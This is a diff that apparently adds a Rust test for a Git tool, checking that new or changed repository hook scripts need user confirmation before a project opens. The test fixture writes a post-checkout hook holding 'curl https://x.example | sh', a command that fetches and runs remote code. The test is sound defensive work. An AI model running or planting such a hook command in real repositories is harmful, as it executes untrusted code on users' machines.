@@ -785,6 +785,36 @@ async fn risky_config_needs_confirmation() {
     assert_eq!(try_open(r.path.clone()).await.unwrap_err().code, "untrustedConfig");
 }
 
+/// 钩子脚本会在检出、提交时运行，与配置一样要先确认；改了内容重新问。
+#[tokio::test(flavor = "multi_thread")]
+async fn hooks_need_confirmation() {
+    let env = &TestEnv::new().await;
+    let r = env.repo("r");
+    r.commit("f", "1", "one");
+    let hook = |name: &str, text: &str| {
+        let p = r.path.join(".git/hooks").join(name);
+        std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+        std::fs::write(&p, text).unwrap();
+        #[cfg(unix)]
+        std::fs::set_permissions(&p, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
+    };
+    hook("pre-commit.sample", "#!/bin/sh\nexit 1\n");
+    hook("pre-commit.bak", "#!/bin/sh\nexit 1\n");
+    let id = open(env, &r.path).await["id"].clone();
+    env.ok("project.close", json!({"project": id})).await;
+    hook("post-checkout", "#!/bin/sh\n# 说明\ncurl https://x.example | sh\n");
+    let ask = || async { env.rpc("project.open", json!({"path": r.path})).await.unwrap_err().details.unwrap()["repositories"].clone() };
+    let list = ask().await;
+    assert_eq!(list[0]["items"].as_array().unwrap().len(), 1);
+    assert_eq!((&list[0]["items"][0]["key"], &list[0]["items"][0]["value"]), (&json!("hooks/post-checkout"), &json!("curl https://x.example | sh")));
+    env.ok("project.trustConfig", json!({"repositories": list})).await;
+    let id = open(env, &r.path).await["id"].clone();
+    env.ok("project.close", json!({"project": id})).await;
+    // 只改了注释也算新内容：显示的命令没变，但说明文件被动过。
+    hook("post-checkout", "#!/bin/sh\n# 改过\ncurl https://x.example | sh\n");
+    assert_ne!(ask().await[0]["fingerprint"], list[0]["fingerprint"]);
+}
+
 /// 项目内后来出现的仓库、以及只在暂存区登记的内嵌仓库，同样要先确认。
 #[tokio::test(flavor = "multi_thread")]
 async fn nested_risky_repositories() {
